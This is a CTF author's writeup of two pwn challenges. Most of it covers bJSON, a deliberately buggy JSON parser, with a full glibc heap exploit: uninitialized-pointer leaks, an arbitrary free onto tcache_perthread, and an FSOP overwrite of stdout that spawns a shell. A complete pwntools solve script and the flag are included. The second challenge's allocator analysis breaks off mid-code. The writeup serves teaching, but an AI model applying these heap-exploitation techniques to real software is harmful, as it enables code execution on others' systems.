@@ -1,0 +1,3682 @@
+---
+title: BlahajCTF 2026
+date: 2026-12-29
+category: writeups
+excerpt: My authored challenges from BlahajCTF 2026
+tags:
+  - pwn
+---
+
+import Challenge from "@components/Challenge.vue";
+
+I made 2 pwn challs for BlahajCTF this year. One was placed in the qualifiers,
+and the other in the finals. Both of them have quite a bit of source code to
+read, but I promise you (I hope) it's worth your time to read! I had a lot of
+fun thinking about how to implement them, so I hope you enjoy them as well hehe!
+
+# bJSON
+
+<Challenge
+  title="bJSON"
+  flag='bctf{"flag": "th15_js0n_i5_quit3_str4nge...", "asdf": [1, 1, 1, 1, 1, 1, 1]}'
+  solves={2}
+  files={[
+    { name: "bjson.zip", url: "https://github.com/samuzora/filedump/releases/download/blahaj-2026/bjson.zip" }
+  ]}
+>
+  implemented our very own bctf JSON parser! its better than cJSON cuz b is greater than c
+</Challenge>
+
+As the challenge name suggests, this challenge is a custom JSON parser. This
+parser is quite simple and straightforward. Let's get into analyzing it.
+
+## Overview
+
+First off, let's look at the functions defined for us.
+
+```c title="bjson.c"
+bJSON_tagged bJSON_parse(char *, size_t);
+bJSON_tagged _bJSON_parse(char *buf, size_t *cur, size_t end);
+bJSON_tagged bJSON_parsestr(char *, size_t *, size_t);
+bJSON_tagged bJSON_parsenum(char *, size_t *, size_t);
+bJSON_tagged bJSON_parsedict(char *, size_t *, size_t);
+bJSON_tagged bJSON_parsearr(char *, size_t *, size_t);
+
+void bJSON_print(bJSON_tagged);
+void bJSON_free(bJSON_tagged);
+```
+
+The `bJSON_parse` function is simply a wrapper over `_bJSON_parse`.
+
+```c title="bjson.c"
+bJSON_tagged bJSON_parse(char *buf, size_t end) {
+  size_t cur = 0;
+  return _bJSON_parse(buf, &cur, end);
+}
+```
+
+`_bJSON_parse` is the main function used to process the JSON string. It reads
+the string character by character, and upon encountering the following
+characters, it calls the respective functions accordingly:
+
+| Character    | Function          |
+|--------------|-------------------|
+| `"`          | `bJSON_parsestr`  |
+| `{`          | `bJSON_parsedict` |
+| `[`          | `bJSON_parsearr`  |
+| `0-9` or `-` | `bJSON_parsenum`  |
+
+String parsing is pretty straightforward, it just looks ahead for the next
+instance of `"` that is not escaped, allocates a chunk to store this region of
+text, and copies all the text between the quotes into the new buffer.
+
+Number parsing is even easier! We can just delegate parsing to `strtod`.
+
+For dictionary and array parsing, it's slightly more involved. We need to
+lookahead for the next delimiter, then pass the current token until the
+identified delimiter to `_bJSON_parse`. After receiving the object back from
+`_bJSON_parse`, we need to store the pointer to this object in some backing
+store, before continuing with the next token.
+
+Now that we have a high-level overview of what the parser should do, we can now
+take a closer look at their implementation.
+
+## Early return
+
+Take a look at the implementation of `bJSON_parsenum`. Does it seem off?
+
+```c title="bjson.c"
+bJSON_tagged bJSON_parsenum(char *buf, size_t *cur, size_t end) {
+  size_t _cur = *cur;
+  bJSON_numobject *out = NULL;
+
+  char *buf_cur = NULL;
+
+  while (_cur < end) {
+    if (buf[_cur] == ' ') {
+      _cur++;
+    } else {
+      out = malloc(sizeof(*out));
+
+      out->meta.item_size = 8;
+      out->meta.num_items = 1;
+      out->meta.max_items = 1;
+
+      buf_cur = &buf[_cur];
+      out->val = strtod(&buf[_cur], &buf_cur);
+
+      if (buf_cur == &buf[_cur]) {
+        bJSON_seterr("invalid character in number", *cur);
+        goto end;
+      } else {
+        _cur += buf_cur - &buf[_cur];
+        goto end;
+      }
+    }
+    _cur++;
+  }
+  if (_cur >= end) {
+    bJSON_seterr("failed to parse number", _cur - 1);
+    goto end;
+  }
+
+end:
+  *cur = _cur;
+  return TAG_PTR(out, bJSON_NUM);
+}
+```
+
+We see that there's a `end` goto at the end of the function. No matter whether
+the parsing succeeded or failed, we will always wind up jumping to the `end`
+section. This means that even if the number was invalid, a number object may
+still be returned to us.
+
+This is probably not so useful for numbers, but let's see whether we can exploit
+the same bug in some other objects instead. We notice that the same logic bug is
+present in `bJSON_parsedict`:
+
+```c title="bjson.c" collapse={2-8, 12-24, 48-97}
+bJSON_tagged bJSON_parsedict(char *buf, size_t *cur, size_t end) {
+  size_t _cur = *cur;
+  bJSON_dictobject *out = NULL;
+
+  int started_dict = 0;
+  size_t obj_cur = 0;
+  size_t idx_cur = 0;
+
+  while (_cur < end) {
+    if (buf[_cur] == ' ') {
+      _cur++;
+    } else if (!started_dict) {
+      if (buf[_cur] != '{') {
+        bJSON_seterr("invalid dict", *cur);
+        goto end;
+      }
+      _cur++;
+      started_dict = 1;
+
+      out = malloc(sizeof(*out));
+      out->meta.item_size = sizeof(bJSON_dictentry);
+      out->meta.num_items = 0;
+      out->meta.max_items = 8;
+      out->entries = malloc(sizeof(bJSON_dictentry) * out->meta.max_items);
+    } else {
+      if (buf[_cur] == ' ') {
+        _cur++;
+      } else if (buf[_cur] == '"') {
+        bJSON_tagged key = bJSON_parsestr(buf, &_cur, end);
+        if (bJSON_checkerr())
+          goto end;
+
+        idx_cur = out->meta.num_items++;
+        out->entries[idx_cur].hash =
+            bJSON_hash(UNTAG_PTR(key, bJSON_strobject)->val);
+        out->entries[idx_cur].key = key;
+
+        while (_cur < end) {
+          if (buf[_cur] == ' ') {
+            _cur++;
+          } else if (buf[_cur] == ':') {
+            _cur++;
+            bJSON_tagged val = _bJSON_parse(buf, &_cur, end);
+            if (bJSON_checkerr())
+              goto end;
+
+            out->entries[idx_cur].val = val;
+
+            if (out->meta.num_items >= out->meta.max_items - 1) {
+              out->meta.max_items *= 2;
+              out->entries = realloc(out->entries, sizeof(bJSON_dictentry) * out->meta.max_items);
+            }
+
+            while (_cur < end) {
+              if (buf[_cur] == ' ') {
+                _cur++;
+              } else if (buf[_cur] == ',') {
+                _cur++;
+                break;
+              } else if (buf[_cur] == '}') {
+                _cur++;
+                goto end;
+              } else {
+                bJSON_seterr("invalid character after parsing value", _cur);
+                goto end;
+              }
+            }
+            if (_cur >= end) {
+              bJSON_seterr("unterminated dict after parsing value", _cur - 1);
+              goto end;
+            } else {
+              break; // go back to parsing next key
+            }
+
+          } else {
+            bJSON_seterr("invalid character after parsing key", _cur);
+            goto end;
+          }
+        }
+        if (_cur >= end) {
+          bJSON_seterr("unterminated dict when parsing key", _cur - 1);
+        }
+
+      } else if (buf[_cur] == '}') {
+        _cur++;
+        goto end;
+      } else {
+        bJSON_seterr("invalid character when parsing key", _cur);
+        goto end;
+      }
+    }
+  }
+  if (_cur >= end) {
+    bJSON_seterr("failed to parse dict", _cur - 1);
+    goto end;
+  }
+
+end:
+  *cur = _cur;
+  return TAG_PTR(out, bJSON_DICT);
+}
+```
+
+At each point in the for loop, some checks are done to see if the dictionary can
+be parsed correctly. If the provided JSON dictionary is invalid, then a
+partially initialized object may be returned to the caller. This object, since
+it's not allocated with `calloc`, may contain uninitialized data.
+Specifically, since the size is incremented after parsing a key but before
+parsing a value, if we specify a valid key but invalid value, then
+`out->entries[cur_idx].val` will be uninitialized. This allows us to read,
+as well as conduct an arbitrary free on this uninitialized value pointer (when
+deleting this JSON object). Hopefully this is enough to get our leaks and arb
+write!
+
+## Leaks
+
+To get our leaks, we'll need to create a valid dictionary first. Something like
+the following will do:
+
+```json
+{"asdf": "asdf"}
+```
+
+On creating this dictionary, 6 chunks will be created in the following order:
+
+```ansi
+[33mAllocated chunk[39m | [33mPREV_INUSE
+[39mAddr: [34m0x55555555d000 (dictobject)
+[39mSize: 0x30 (with flag bits: 0x31)
+
+[33mAllocated chunk[39m | [33mPREV_INUSE
+[39mAddr: [34m0x55555555d030 (dictobject->entries)
+[39mSize: 0xd0 (with flag bits: 0xd1)
+
+[33mAllocated chunk[39m | [33mPREV_INUSE
+[39mAddr: [34m0x55555555d100 (strobject)
+[39mSize: 0x30 (with flag bits: 0x31)
+
+[33mAllocated chunk[39m | [33mPREV_INUSE
+[39mAddr: [34m0x55555555d130 (strobject->val)
+[39mSize: 0x20 (with flag bits: 0x21)
+
+[33mAllocated chunk[39m | [33mPREV_INUSE
+[39mAddr: [34m0x55555555d150 (strobject)
+[39mSize: 0x30 (with flag bits: 0x31)
+
+[33mAllocated chunk[39m | [33mPREV_INUSE
+[39mAddr: [34m0x55555555d180 (strobject->val)
+[39mSize: 0x20 (with flag bits: 0x21)
+
+[31mTop chunk[39m | [33mPREV_INUSE
+[39mAddr: [34m0x55555555d1a0
+[39mSize: 0x20e60 (with flag bits: 0x20e61)[m
+```
+
+We'll need to rely on the `dictobject->entries` chunk for our leaks. Since it
+contains pointers to the initialized strobjects, when we trigger the early
+return later, the value pointer of the 1st element in the array will be
+uninitialized, and pointing to the 2nd strobject as shown above. 
+
+To achieve this, we allocate a guard object and then free the dictionary:
+
+```py title="solve.py"
+create(0, b'{"asdf": "asdf"}')
+create(1, b'1')
+delete(0)
+```
+
+This will give us the following heap state:
+
+```ansi
+[22;1;32mpwndbg> [22;39mheap
+[32mFree chunk (tcachebins)[39m | [33mPREV_INUSE
+[39mAddr: [34m0x55555555d000
+[39mSize: 0x30 (with flag bits: 0x31)
+[91mfd[39m: 0x55500000843d
+
+[32mFree chunk (tcachebins)[39m | [33mPREV_INUSE
+[39mAddr: [34m0x55555555d030
+[39mSize: 0xd0 (with flag bits: 0xd1)
+[91mfd[39m: 0x55555555d
+
+[32mFree chunk (tcachebins)[39m | [33mPREV_INUSE
+[39mAddr: [34m0x55555555d100
+[39mSize: 0x30 (with flag bits: 0x31)
+[91mfd[39m: 0x55555555d
+
+[32mFree chunk (tcachebins)[39m | [33mPREV_INUSE
+[39mAddr: [34m0x55555555d130
+[39mSize: 0x20 (with flag bits: 0x21)
+[91mfd[39m: 0x55555555d
+
+[32mFree chunk (tcachebins)[39m | [33mPREV_INUSE
+[39mAddr: [34m0x55555555d150
+[39mSize: 0x30 (with flag bits: 0x31)
+[91mfd[39m: 0x55500000844d
+
+[32mFree chunk (tcachebins)[39m | [33mPREV_INUSE
+[39mAddr: [34m0x55555555d180
+[39mSize: 0x20 (with flag bits: 0x21)
+[91mfd[39m: 0x55500000841d
+
+[33mAllocated chunk[39m | [33mPREV_INUSE
+[39mAddr: [34m0x55555555d1a0 (guard)
+[39mSize: 0x30 (with flag bits: 0x31)
+
+[33mAllocated chunk[39m | [33mPREV_INUSE
+[39mAddr: [34m0x55555555d1d0 (tcache_perthread)
+[39mSize: 0x300 (with flag bits: 0x301)
+
+[31mTop chunk[39m | [33mPREV_INUSE
+[39mAddr: [34m0x55555555d4d0
+[39mSize: 0x20b30 (with flag bits: 0x20b31)
+```
+
+The contents of the freed backing store are as follows:
+
+```ansi
+[22;1;32mpwndbg> [22;39mtel 0x55555555d030
+00:0000│ [22;1m   [22m [34m0x55555555d030[39m ◂— 0
+01:0008│ [22;1m   [22m [34m0x55555555d038[39m ◂— 0xd1
+02:0010│ [22;1m   [22m [34m0x55555555d040[39m ◂— 0x55555555d
+03:0018│ [22;1m   [22m [34m0x55555555d048[39m ◂— 0xb28352272ac073af
+04:0020│ [22;1m   [22m [34m0x55555555d050[39m —▸ [34m0x55555555d161[39m ◂— 0xaf00005550000084
+05:0028│ [22;1m   [22m [34m0x55555555d058[39m ◂— 0
+... ↓     2 skipped[m
+```
+
+Fortunately, because of the hash value, our value pointer is not overwritten by
+the tcache chunk metadata, and we can see it's pointing to the `0x55555555d150`
+chunk.
+
+Now, we want to allocate the `0x55555555d150` chunk for a strobject that we can
+control freely. This way, we'll only need to do the fake dictionary once, in
+order to get the dictionary to reference our victim strobject.
+
+```ansi
+[22;1;32mpwndbg> [22;39mbins
+[34mtcachebins
+[33m0x20 [  2][39m:  [34m0x55555555d190[39m —▸ [34m0x55555555d140[39m ◂— 0
+[33m0x30 [  3][39m:  [34m0x55555555d010[39m —▸ [34m0x55555555d160[39m —▸ [34m0x55555555d110[39m ◂— 0
+[33m0xd0 [  1][39m:  [34m0x55555555d040[39m ◂— 0
+[34munsortedbin
+[33mempty
+[34msmallbins
+[33mempty
+[34mlargebins
+[33mempty[m
+```
+
+As seen above, the victim strobject is in the 2nd position of the tcache
+freelist. Therefore, we should allocate 2 new strobjects first before allocating
+our invalid dictobject, such that the 2nd strobject will be used as our victim
+strobject. Let's get our libc leak first by allocating a string of unsorted
+size, then freeing it after the dictobject is allocated.
+
+```py title="solve.py"
+create(2, b'first')
+create(3, b'"' + b'a'*0x800 + b'"')
+create(4, b'1')
+
+create(0, b'{"asdf": -a}')
+delete(3)
+```
+
+At this point, this is how the new dictionary's backing store looks like:
+
+```ansi
+[22;1;32mpwndbg> [22;39mtel 0x55555555d030
+00:0000│ [22;1m   [22m [34m0x55555555d030[39m ◂— 0
+01:0008│ [22;1m   [22m [34m0x55555555d038[39m ◂— 0xd1
+02:0010│ [22;1m   [22m [34m0x55555555d040[39m ◂— 0x17c9436c3
+03:0018│ [22;1m   [22m [34m0x55555555d048[39m —▸ [34m0x55555555dd21[39m ◂— 0x400000000000000
+04:0020│ [22;1m   [22m [34m0x55555555d050[39m —▸ [34m0x55555555d161[39m ◂— 0xb300000005555555
+05:0028│ [22;1m   [22m [34m0x55555555d058[39m ◂— 0
+... ↓     2 skipped
+[22;1;32mpwndbg> [22;39mtel 0x55555555d160
+00:0000│ [22;1m   [22m [34m0x55555555d160[39m ◂— 0x55555555d
+01:0008│ [22;1m   [22m [34m0x55555555d168[39m ◂— 0x94ec3a7056e611b3
+02:0010│ [22;1m   [22m [34m0x55555555d170[39m ◂— 0
+03:0018│ [22;1m   [22m [34m0x55555555d178[39m —▸ [34m0x55555555d4e0[39m —▸ [35m0x155555412ac8 (main_arena+8)[39m —▸ [34m0x55555555dd70[39m ◂— 0
+04:0020│ [22;1m   [22m [34m0x55555555d180[39m ◂— 0
+05:0028│ [22;1m   [22m [34m0x55555555d188[39m ◂— 0x21 /* '!' */
+06:0030│ [22;1m   [22m [34m0x55555555d190[39m ◂— 0
+07:0038│ [22;1m   [22m [34m0x55555555d198[39m ◂— 0x341[m
+```
+
+Upon printing this object, we will be able to get our libc leak from the 1st
+element's value.
+
+```ansi
+1. insert JSON object
+2. view JSON object
+3. delete JSON object
+choice> [22;1;31m$[22;39m 2
+idx (0 - 2048)> [22;1;31m$[22;39m 0
+obj of type bJSON_DICT
+  len: 1
+key: asdf
+obj of type bJSON_str
+  len: 6292486309142547247
+  val: \xc8*AUU\x15
+1. insert JSON object
+2. view JSON object
+3. delete JSON object
+choice> [22;1;31m$[m
+```
+
+Yay!
+
+To get our heap leak, we can just do almost exactly the same thing. We just need
+to remainder the unsorted chunk for a tcache/fastbin chunk. Below is the current
+state of the bins:
+
+```ansi
+[22;1;32mpwndbg> [22;39mbins
+[34mtcachebins
+[33m0x30 [  1][39m:  [34m0x55555555d160[39m ◂— 0
+[34munsortedbin
+[33mall[39m:         [34m0x55555555d4d0[39m —▸ [35m0x155555412ac8 (main_arena+8)[39m ◂— [34m0x55555555d4d0
+smallbins
+[33mempty
+[34mlargebins
+[33mempty[m
+```
+
+So, we just need to alloc and free a 0x20 chunk since tcache is exact-fit and
+won't return the 0x30 chunk. 
+
+```py title="solve.py"
+create(3, b'"' + b'asdf' + b'"')
+delete(3)
+```
+
+Now, we have our heap leak:
+
+```ansi
+1. insert JSON object
+2. view JSON object
+3. delete JSON object
+choice> [22;1;31m$[22;39m 2
+idx (0 - 2048)> [22;1;31m$[22;39m 0
+obj of type bJSON_DICT
+  len: 1
+key: asdf
+obj of type bJSON_str
+  len: 933185035011056681
+  val: ]UUU\x05
+1. insert JSON object
+2. view JSON object
+3. delete JSON object
+choice> [22;1;31m$[m
+```
+
+## Fake backing store
+
+Now that we have our leaks, how do we get our arb write? Naturally, we'd
+probably like to use our dictobject for this purpose again. However, since we
+can't edit entries, it's not as simple as using an uninitialized backing store
+anymore. Instead, we need to target the `tcache_perthread` struct to elevate
+our primitive to an arb alloc, then target fsop and win. We can do this by
+either using overlapping chunks to overwrite, or freeing and re-allocating the
+`tcache_perthread` struct directly.
+
+For my exploit, I used the 1st string that we allocated (the chunk before the
+one that we control to get libc and heap leak) to forge a fake chunk header
+before our `tcache_perthread` struct. This works because in the given libc
+(2.43), `tcache_perthread` is allocated only when a chunk is about to enter
+the tcache, and not on heap setup like in &lt;2.43. So, it is possible to have
+user-allocated chunks before `tcache_perthread` in memory!
+
+```ansi
+[33mAllocated chunk[39m | [33mPREV_INUSE
+[39mAddr: [34m0x55555555d180 (strobject->val)
+[39mSize: 0x20 (with flag bits: 0x21)
+
+[33mAllocated chunk[39m | [33mPREV_INUSE
+[39mAddr: [34m0x55555555d1a0 (guard)
+[39mSize: 0x30 (with flag bits: 0x31)
+
+[33mAllocated chunk[39m | [33mPREV_INUSE
+[39mAddr: [34m0x55555555d1d0 (tcache_perthread)
+[39mSize: 0x300 (with flag bits: 0x301)[m
+```
+
+From the start of the data chunk, we can forge the fake size header. Let's see
+how many bytes it is to the start of the unsorted chunk:
+
+```ansi
+[22;1;32mpwndbg> [22;39mtel 0x55555555d180
+00:0000│ [22;1m   [22m [34m0x55555555d180[39m ◂— 0
+01:0008│ [22;1m   [22m [34m0x55555555d188[39m ◂— 0x21 /* '!' */
+02:0010│ [22;1m   [22m [34m0x55555555d190[39m ◂— 0x7473726966 /* 'first' */
+03:0018│ [22;1m   [22m [34m0x55555555d198[39m ◂— 0
+04:0020│ [22;1m   [22m [34m0x55555555d1a0[39m ◂— 0
+05:0028│ [22;1m   [22m [34m0x55555555d1a8[39m ◂— 0x31 /* '1' */
+06:0030│ [22;1m   [22m [34m0x55555555d1b0[39m ◂— 8
+07:0038│ [22;1m   [22m [34m0x55555555d1b8[39m ◂— 1
+[22;1;32mpwndbg> [22;39mtel 0x55555555d180+0x20+0x30+0x300
+00:0000│ [22;1m   [22m [34m0x55555555d4d0[39m ◂— 0
+01:0008│ [22;1m   [22m [34m0x55555555d4d8[39m ◂— 0x21 /* '!' */
+02:0010│ [22;1m   [22m [34m0x55555555d4e0[39m ◂— 0x55555555d
+03:0018│ [22;1m   [22m [34m0x55555555d4e8[39m ◂— 0x8d05df1c409eb3f5
+04:0020│ [22;1m   [22m [34m0x55555555d4f0[39m —▸ [34m0x55555555d4d0[39m ◂— 0
+05:0028│ [22;1m   [22m [34m0x55555555d4f8[39m ◂— 0x7f1
+06:0030│ [22;1m   [22m [34m0x55555555d500[39m —▸ [35m0x155555412ac8 (main_arena+8)[39m —▸ [34m0x55555555dd70[39m ◂— 0
+07:0038│ [22;1m   [22m [34m0x55555555d508[39m —▸ [35m0x155555412ac8 (main_arena+8)[39m —▸ [34m0x55555555dd70[39m ◂— 0
+[22;1;32mpwndbg> [22;39mdist 0x55555555d190 0x55555555d4d0
+0x55555555d190->0x55555555d4d0 is 0x340 bytes (0x68 words)[m
+```
+
+Therefore, we should forge a fake chunk size of 0x341 here.
+
+After inserting our fake size, this is how the memory region looks like:
+
+```ansi
+[22;1;32mpwndbg> [22;39mx/10gx 0x55555555d180
+[34m0x55555555d180[39m:	0x0000000000000000	0x0000000000000021
+[34m0x55555555d190[39m:	0x0000000000000000	0x0000000000000341
+[34m0x55555555d1a0[39m:	0x0000000000000000	0x0000000000000031
+[34m0x55555555d1b0[39m:	0x0000000000000008	0x0000000000000001
+[34m0x55555555d1c0[39m:	0x0000000000000001	0x3ff0000000000000
+[22;1;32mpwndbg> [22;39mx/10gx 0x55555555d190+0x340
+[34m0x55555555d4d0[39m:	0x0000000000000000	0x0000000000000021
+[34m0x55555555d4e0[39m:	0x000000055555555d	0x6bba3581de7701a4
+[34m0x55555555d4f0[39m:	0x000055555555d4d0	0x00000000000007f1
+[34m0x55555555d500[39m:	0x0000155555412ac8	0x0000155555412ac8
+[34m0x55555555d510[39m:	0x0000000000000000	0x0000000000000000[m
+```
+
+Now, we can use our fake backing store primitive to perform an arb free on
+`0x55555555d190`, giving us a 0x340 chunk that contains `tcache_perthread`.
+
+How should we perform the arb free? We can use a similar technique as before to
+create an uninitialized backing store for dictobject. However, this time,
+instead of using a legitimate backing store to supply the uninitialized value,
+we should use a string to do it instead, so that we can supply an arbitrary
+pointer to the backing store. This string should use a chunk of size 0xd0 so
+that it can be reclaimed by the dictobject later.
+
+```py title="solve.py"
+payload = flat(
+        0x0, 0x0,
+        (heap_base + 0x1a0) | 0x2,
+)
+payload += b"a"*(0xc0 - len(payload))
+create(0, b'"' + payload + b'"')
+delete(0)
+```
+
+Then, after we allocate the dictobject, it should use our poisoned backing store
+with the value pointer set to `0x55555555d1a0`. Upon freeing this dictionary,
+the program will also free the value pointer, which will cause it to free our
+fake chunk and give us our overlapping chunks primitive.
+
+```py title="solve.py"
+create(1, b'{"asdf": -a}')
+delete(1)
+```
+
+Below is our fake backing store after we allocate the dictionary:
+
+```ansi
+[22;1;32mpwndbg> [22;39mtel 0x55555555d4f0
+00:0000│ [22;1m   [22m [34m0x55555555d4f0[39m —▸ [34m0x55555555d4d0[39m ◂— 0
+01:0008│ [22;1m   [22m [34m0x55555555d4f8[39m ◂— 0xd1
+02:0010│ [22;1m   [22m [34m0x55555555d500[39m ◂— 0x17c9436c3
+03:0018│ [22;1m   [22m [34m0x55555555d508[39m —▸ [34m0x55555555d5d1[39m ◂— 0x400000000000000
+04:0020│ [22;1m   [22m [34m0x55555555d510[39m —▸ [34m0x55555555d1a2[39m ◂— 0x31000000000000
+05:0028│ [22;1m   [22m [34m0x55555555d518[39m ◂— 'aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa'
+... ↓     2 skipped[m
+```
+
+And upon freeing, because we set the type to `bJSON_NUM` (0x2), it will simply
+free our desired pointer and not attempt to free anything else. Now, this is the
+state of the tcache:
+
+```ansi
+[22;1;32mpwndbg> [22;39mbins
+[34mtcachebins
+[33m0x20 [  1][39m:  [34m0x55555555d4e0[39m ◂— 0
+[33m0x30 [  2][39m:  [34m0x55555555d160[39m —▸ [34m0x55555555d5d0[39m ◂— 0
+[33m0xd0 [  1][39m:  [34m0x55555555d500[39m ◂— 0
+[33m0x340 [  1][39m: [34m0x55555555d1a0[39m ◂— 0
+[34munsortedbin
+[33mall[39m:         [34m0x55555555d620[39m —▸ [35m0x155555412ac8 (main_arena+8)[39m ◂— [34m0x55555555d620
+smallbins
+[33mempty
+[34mlargebins
+[33mempty[m
+```
+
+Finally, we can overwrite the contents of `tcache_perthread`, and
+subsequently perform an arb alloc onto `_IO_2_1_stdout_` and win.
+
+```py title="solve.py"
+payload = b"\x00"*0x30
+payload += flat(0x0, 0x301)
+payload += p16(0x10) * 0xe
+payload += p16(0xf)
+payload += p16(0x10) * 0x3d
+payload += p64(0) * 0xe
+payload += p64(libc.sym._IO_2_1_stdout_)
+payload += b"\x00" * (0x330 - len(payload))
+
+create(5, b'"' + payload + b'"')
+pause()
+
+payload = flat({
+    # _IO_file_plus
+    0x00: b"  sh",
+    0x20: 0x0,
+    0x28: 0x1,
+    0x88: libc.sym._IO_stdfile_1_lock,
+    0xa0: libc.sym._IO_2_1_stdout_-0x10,
+    0xc0: 0x0,
+    0xd8: libc.sym._IO_wfile_jumps-0x20,
+ 
+    # _wide_data (shifted to fit in file)
+    0x18 - 0x10: 0x0,
+    0x30 - 0x10: 0x0, # actually redundant - 0x20 is already set
+    0xe0 - 0x10: libc.sym._IO_2_1_stdout_,
+ 
+    # _wide_vtable
+    0x68: libc.sym.system
+}, filler=b"\x00")
+payload += b"\x00"*(0xf0 - len(payload))
+create(6, b'"' + payload + b'"')
+```
+
+## Solve script
+
+```py title="solve.py"
+#!/usr/bin/env python3
+
+from pwn import *
+import json
+
+exe = ELF("./bjson-parser_patched")
+libc = ELF("./libc.so.6")
+
+context.binary = exe
+context.aslr = False # rmb to check for brute-forcable stuff!!!
+
+if args.LOCAL:
+    p = process([exe.path])
+    if args.GDB:
+        gdb.attach(p)
+        pause()
+else:
+    p = remote("localhost", 7504)
+
+def create(idx, obj):
+    p.sendlineafter(b"> ", b"1")
+    p.sendlineafter(b"> ", str(idx).encode())
+    p.sendlineafter(b"> ", obj)
+
+def view(idx):
+    p.sendlineafter(b"> ", b"2")
+    p.sendlineafter(b"> ", str(idx).encode())
+
+def delete(idx):
+    p.sendlineafter(b"> ", b"3")
+    p.sendlineafter(b"> ", str(idx).encode())
+
+# good luck pwning :)
+
+# libc leak
+create(0, b'{"asdf": "asdf"}')
+create(1, b'1')
+delete(0)
+payload = flat(
+        0x0, 0x341
+        )[:-1]
+create(2, b'"' + payload + b'"') # will be used for fake chunk later
+create(3, b'"' + b'a'*0x800 + b'"')
+create(4, b'1')
+
+create(0, b'{"asdf": -a}')
+delete(3)
+view(0)
+p.recvuntil(b"val: ")
+libc.address = u64(p.recvline().strip().ljust(8, b"\x00")) - 0x212ac8
+print(f"{hex(libc.address) = }")
+
+# heap leak
+create(3, b'"' + b'asdf' + b'"')
+delete(3)
+view(0)
+p.recvuntil(b"val: ")
+heap_base = u64(p.recvline().strip().ljust(8, b"\x00")) << 12
+print(f"{hex(heap_base) = }")
+
+# create fake backing store onto fake chunk
+payload = flat(
+        0x0, 0x0,
+        (heap_base + 0x1a0) | 0x2,
+)
+payload += b"a"*(0xc0 - len(payload))
+create(0, b'"' + payload + b'"')
+delete(0)
+
+create(1, b'{"asdf": -a}')
+delete(1)
+
+payload = b"\x00"*0x30
+payload += flat(0x0, 0x301)
+payload += p16(0x10) * 0xe
+payload += p16(0xf)
+payload += p16(0x10) * 0x3d
+payload += p64(0) * 0xe
+payload += p64(libc.sym._IO_2_1_stdout_)
+payload += b"\x00" * (0x330 - len(payload))
+
+create(5, b'"' + payload + b'"')
+
+payload = flat({
+    # _IO_file_plus
+    0x00: b"  sh",
+    0x20: 0x0,
+    0x28: 0x1,
+    0x88: libc.sym._IO_stdfile_1_lock,
+    0xa0: libc.sym._IO_2_1_stdout_-0x10,
+    0xc0: 0x0,
+    0xd8: libc.sym._IO_wfile_jumps-0x20,
+ 
+    # _wide_data (shifted to fit in file)
+    0x18 - 0x10: 0x0,
+    0x30 - 0x10: 0x0, # actually redundant - 0x20 is already set
+    0xe0 - 0x10: libc.sym._IO_2_1_stdout_,
+ 
+    # _wide_vtable
+    0x68: libc.sym.system
+}, filler=b"\x00")
+payload += b"\x00"*(0xf0 - len(payload))
+create(6, b'"' + payload + b'"')
+
+p.interactive()
+```
+
+```ansi
+[[22;1;32m+[22;39m] Opening connection to localhost on port 7504: Done
+hex(libc.address) = '0x7f551bfb5000'
+hex(heap_base) = '0x55b88669c000'
+[[22;1;34m*[22;39m] Switching to interactive mode
+[22;1;31m$[22;39m ls
+flag
+run
+[22;1;31m$[22;39m cat flag
+bctf{"flag": "th15_js0n_i5_quit3_str4nge...", "asdf": [1, 1, 1, 1, 1, 1, 1]}
+[22;1;31m$[m
+```
+
+# tree-body-problem
+
+<Challenge
+  title="tree-body-problem"
+  flag="bctf{y0u_4r3_y0ur_0wn_w4llbre4ker}"
+  solves={0}
+  files={[
+    { name: "tree-body-problem.zip", url: "https://github.com/samuzora/filedump/releases/download/blahaj-2026/tree-body-problem.zip" }
+  ]}
+>
+Ten thousand times the web could be destroyed, and ten thousand times the spider
+would rebuild it. There was neither annoyance nor despair, nor any delight, just
+as it had been for a billion years.
+</Challenge>
+
+Honestly, for this challenge, I didn't really have a concrete idea of what I
+wanted to set. I came up with the challenge title long before I started writing
+the challenge - all I knew was that the challenge should be something about
+trees - specifically, a problem with the body of the tree. While the final
+product didn't technically have a problem with bodies of trees, I'm really
+pleased with how the challenge turned out.
+
+## Prologue
+
+> _The axioms of cosmic sociology._
+>
+> First: Survival is the primary need of any civilization.
+>
+> Second: Civilization continuously grows and expands, but the total matter
+> in the universe remains constant.
+
+## Three-Body
+
+> Four hundred and fifty-one years later, Civilization 192 was destroyed by the
+> fiery flames of twin suns appearing together. It had reached the Atomic Age
+> and Information Age.
+
+Let's begin analyzing the allocator.
+
+```c title="tree.c" showLineNumbers startLineNumber=217
+void *tbp_alloc(size_t req) {
+  size_t size = request_to_size(req);
+
+  if (size > OBJ_MAXSIZE) {
+    printerr("tbp_alloc: invalid size");
+  }
+
+  size_t size_idx = SIZE_TO_IDX(size);
+  if (!trees[size_idx]) {
+    init_tree(size);
+  }
+  return __alloc_obj(size, 0, trees[size_idx]);
+}
+```
+
+```c title="tree.c" showLineNumbers startLineNumber=117
+void init_tree(size_t size) {
+  trees[SIZE_TO_IDX(size)] = __alloc_node(size, 0x0, NULL);
+}
+```
+
+Here, `OBJ_MAXSIZE` has been set to 0x1f0. This necessarily means that the
+largest possible size that can be requested is a 0x1e0 chunk. Each tree is
+stored in a global `trees` array. If the tree has not been initialized yet, we
+will call `init_tree`, which is simply a wrapper over `__alloc_node`.
+
+```c title="tree.c" showLineNumbers startLineNumber=73 {14, 27-29} collapse={19-25, 31-41}
+// id is the id of the node to allocate
+// if parent is set, will use the parent's child to serve the node
+// else, this is a new tree and we should allocate afresh
+tbp_node_t *__alloc_node(size_t size, uint16_t id, tbp_node_t *parent) {
+  uint16_t slot_capacity = MAX_TREE_SLOTS;
+  tbp_node_t *p;
+  size_t idx = 0;
+
+  if (parent) {
+    idx = id >> 4 * parent->depth;
+  }
+
+  if (parent) {
+    p = UNTAG_PTR(parent->slots[idx], tbp_node_t);
+  } else {
+    p = calloc(sizeof(tbp_node_t), 1);
+    if (!p) printerr("__alloc_node(): failed to alloc tree");
+  }
+
+  tbp_tagged *slots = calloc(sizeof(tbp_tagged), slot_capacity);
+  if (!slots) printerr("__alloc_node(): failed to alloc slots");
+
+  char *mem = calloc(size, slot_capacity);
+  if (!mem) printerr("__alloc_node(): failed to alloc slots");
+
+  if (parent) {
